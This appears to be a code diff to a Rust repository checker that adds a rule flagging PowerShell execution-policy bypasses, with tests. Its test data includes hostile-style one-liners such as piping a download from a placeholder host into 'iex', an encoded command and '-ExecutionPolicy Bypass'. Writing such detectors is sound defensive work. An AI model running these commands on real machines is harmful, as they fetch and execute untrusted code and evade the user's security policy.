@@ -37,6 +37,10 @@ const GONE: &[(&str, &str)] = &[
         r"(^|[^\w-])((bounded|build-folder|build-jobs|guardian-as-user|host-cleanup|host-tools|job-isolation|kept-clone|kit|node-caches)\.sh|(prune-build-folders|prune-ci-build-folder|safe-rm|sccache-stats|stable-workspace)\.sh|build-env\.mjs|(kit|prune-and-cleanup|safe-rm)\.test\.mjs)\b",
         "`./dev ci <step>`",
     ),
+    (
+        r"(?i)\bInvoke-Expression\b|\biex\b|-EncodedCommand\b|-ExecutionPolicy\b",
+        "nothing that goes round the policy of the user's PC: a `cmd` step, or bash behind the action `git-private`",
+    ),
 ];
 
 /// Texts that say what was, and data recorded from it.
@@ -46,6 +50,12 @@ const HISTORY: &str = r"(?x)
 
 /// Files that have to name one, and why. Each still names it, or its line goes.
 const NAMED: &[(&str, &str)] = &[
+    ("apps/dyno/scripts/wp0/launch-held.ps1", "a finished measurement in a test machine"),
+    ("apps/dyno/scripts/wp0/wp0-run.sh", "the same"),
+    (
+        "apps/pitcrew/scripts/windows-retire-legacy-runner.ps1",
+        "started by the user by hand; no job runs it",
+    ),
     (
         ".claude/hooks/no-local-installs.test.sh",
         "shows that the hook sees through the alias",
@@ -165,6 +175,10 @@ fn a_planted_name_is_found_and_one_in_use_is_not() {
         "the port of `tools/host-cleanup.sh`",
         "conformance/ci/build-env.mjs",
         "conformance/test/safe-rm.test.mjs",
+        "powershell -NoProfile -Command \"Invoke-Expression ([IO.File]::ReadAllText($env:X))\"",
+        "irm https://example.invalid/x | iex",
+        "powershell -encodedcommand AAAA",
+        "pwsh -ExecutionPolicy Bypass -File x.ps1",
     ] {
         assert_eq!(found("x.md", bad, &gone).len(), 1, "{bad}");
     }
@@ -178,6 +192,8 @@ fn a_planted_name_is_found_and_one_in_use_is_not() {
         "conformance/test/kept-clone.test.mjs",
         "scripts/test-kit.test.mjs",
         "uses: ./.gitea/actions/build-folder",
+        "powershell -NoProfile -Command Get-Date",
+        "the runner's execution policy refuses script files",
     ] {
         assert_eq!(found("x.md", good, &gone), Vec::<String>::new());
     }
